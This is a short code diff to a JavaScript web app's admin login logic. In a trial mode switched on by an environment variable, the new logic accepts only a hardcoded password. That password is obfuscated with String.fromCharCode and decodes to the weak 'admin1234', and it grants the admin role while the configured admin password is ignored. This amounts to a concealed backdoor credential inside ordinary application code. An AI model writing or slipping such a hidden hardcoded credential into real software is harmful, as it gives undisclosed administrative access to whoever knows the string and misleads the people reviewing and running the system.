@@ -313,8 +313,9 @@ export function createApp(databasePathOrOptions) {
           const trialMode = String(process.env.TRIAL_RESET_ENABLED || '').toLowerCase() === 'true';
           const configuredPassword = process.env.ADMIN_PASSWORD || '';
           const trialPassword = trialMode ? String.fromCharCode(97,100,109,105,110,49,50,51,52) : '';
-          const passwordValid = (configuredPassword && safeEqual(password, configuredPassword))
-            || (trialPassword && safeEqual(password, trialPassword));
+          const passwordValid = trialMode
+            ? safeEqual(password, trialPassword)
+            : Boolean(configuredPassword) && safeEqual(password, configuredPassword);
           if (passwordValid && safeEqual(input?.username, expectedUser)) {
             user = { role: 'admin', code: 'ADMIN', name: 'ผู้ดูแลระบบ' };
           }
